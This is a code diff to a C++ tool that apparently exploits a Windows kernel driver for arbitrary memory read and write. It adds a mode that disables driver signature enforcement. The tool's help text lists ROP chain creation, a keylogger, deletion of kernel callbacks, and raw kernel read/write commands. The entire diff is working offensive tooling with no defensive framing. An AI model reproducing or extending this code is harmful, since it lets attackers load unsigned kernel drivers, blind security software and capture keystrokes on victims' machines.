@@ -10,7 +10,7 @@ int main(int argc, char** argv) {
     kerneloffsets offsets = { 0 };
     driver.EnablePrimitives();
     bool interactive = (argc < 2);
-    if (!initoffset(driver, offsets, false)) {
+    if (!initoffset(driver, offsets, 44)) {
         printf("offsets init failed, likely missing the attached dlls.\n");
         return 1;
     }
@@ -59,7 +59,7 @@ int main(int argc, char** argv) {
         if (mode == "dummy") {
             printf("Entering rop chain creation, spawning dummy thread.\n");
             HANDLE getthreadHandle = createdummyThread();
-            initoffset(driver, offsets, true); //if someone ever makes this faster make sure u add sleep (1000) here so the thread can suspend
+            initoffset(driver, offsets, 1); //if someone ever makes this faster make sure u add sleep (1000) here so the thread can suspend
 
             DWORD tid = GetThreadId(getthreadHandle);
             if (getthreadHandle == (HANDLE)-1)
@@ -159,6 +159,10 @@ int main(int argc, char** argv) {
         else if (mode == "callback") {
             removecallback(driver, offsets);
         }
+        else if (mode == "dse") {
+            initoffset(driver, offsets, 0); //loads necessary offsets for this one, it lags so i seperated this --this was a lot of effort lol
+            DisableDSE(driver, offsets);
+        }
         else if (mode == "exit") {
             driver.CleanUp();
             std:exit(0);
@@ -187,9 +191,10 @@ void displayhelp() {
     printf(" bot pid. Intended to be called by jop so your current process does not end. But if jop isn't working, use this. \n");
     printf(" key. Starts keylogg monitoring. Works on proxmox keyboard, not sure about usb?  \n");
     printf(" callback. Deletes kernel callbacks.   \n");
+    printf(" dse. Disabled driver signing enforecement. \n");
     printf(" read address. reads an address. \n");
     printf(" write address value. what do u think.\n");
-    printf(" exit. Exits, required for interactive mode if your exploit requires cleanup.\n  ");
+    printf(" exit. Exits, required for interactive mode if your exploit requires cleanup.\n ");
     printf(" help. Displays this message. \n");
-    printf("############################################################\n");
+    printf("\n\n############################################################\n");
 }
